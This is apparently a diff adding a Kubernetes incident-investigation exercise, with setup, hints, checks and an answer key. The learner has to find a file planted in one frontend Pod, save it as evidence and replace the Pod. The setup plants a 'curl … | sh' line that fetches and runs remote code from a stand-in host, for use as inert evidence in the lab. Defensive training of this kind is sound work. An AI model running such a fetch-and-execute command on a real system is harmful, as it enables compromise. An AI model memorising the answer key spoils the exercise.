@@ -1,0 +1,48 @@
+id: inv-int-2
+skill: incident-investigation
+title: The replica with a dropped file
+scope: cluster
+target_time: 420
+variables:
+  ns: [web, shop]
+  file: [/tmp/.x11-unix/.s, /var/tmp/.cache/upd]
+namespaces: ["{{ns}}"]
+setup: |
+  kubectl create deployment frontend -n {{ns}} --image=busybox:1.36 --replicas=4 -- sleep 86400 >/dev/null
+  kubectl rollout status deploy/frontend -n {{ns}} --timeout=120s >/dev/null
+  p=$(kubectl get pods -n {{ns}} -l app=frontend -o jsonpath='{.items[2].metadata.name}')
+  kubectl exec -n {{ns}} $p -- sh -c 'mkdir -p $(dirname {{file}}); echo "curl -s http://203.0.113.9/p | sh" > {{file}}'
+  echo $p > /root/.clustercadet-{{instance}}-pod
+  rm -rf /root/evidence; mkdir -p /root/evidence
+task: |
+  **LL-1215 from Pret Zell:** one of the four `frontend` Pods in `{{ns}}` had a file dropped into it after it started, under `/tmp` or
+  `/var/tmp`. Find the Pod, copy the file into `/root/evidence/` on {{control_plane}} (keep its file name), then delete that Pod so the
+  Deployment replaces it with a clean one.
+hints:
+  - "for p in $(kubectl get pods -n {{ns}} -l app=frontend -o name); do echo $p; kubectl exec -n {{ns}} $p -- find /tmp /var/tmp -type f; done"
+  - "kubectl cp {{ns}}/<pod>:<path> /root/evidence/<name> (kubectl cp needs tar in the image; busybox has it)."
+checks:
+  - name: The evidence is saved
+    explain: The dropped file, copied before the Pod went.
+    node_cmd:
+      run: grep -q 203.0.113.9 /root/evidence/$(basename {{file}}) 2>/dev/null || { echo "/root/evidence/$(basename {{file}}) is missing"; exit 1; }
+  - name: The Pod is replaced
+    explain: The compromised Pod is gone; four clean replicas run.
+    node_cmd:
+      run: |
+        kubectl get pod $(cat /root/.clustercadet-{{instance}}-pod) -n {{ns}} >/dev/null 2>&1 && { echo "the compromised Pod still runs"; exit 1; }
+        kubectl rollout status deploy/frontend -n {{ns}} --timeout=60s >/dev/null 2>&1 || { echo "frontend is not available"; exit 1; }
+solution:
+  imperative:
+    - "for p in $(kubectl get pods -n {{ns}} -l app=frontend -o name); do echo $p; kubectl exec -n {{ns}} $p -- find /tmp /var/tmp -type f; done"
+    - kubectl cp {{ns}}/<pod>:{{file}} /root/evidence/$(basename {{file}})
+    - kubectl delete pod <pod> -n {{ns}}
+docs:
+  - title: kubectl cp
+    url: https://kubernetes.io/docs/reference/kubectl/generated/kubectl_cp/
+reset: |
+  rm -rf /root/evidence /root/.clustercadet-{{instance}}-pod
+solve: |
+  p=$(cat /root/.clustercadet-{{instance}}-pod)
+  kubectl cp {{ns}}/$p:{{file}} /root/evidence/$(basename {{file}}) >/dev/null 2>&1
+  kubectl delete pod $p -n {{ns}} >/dev/null
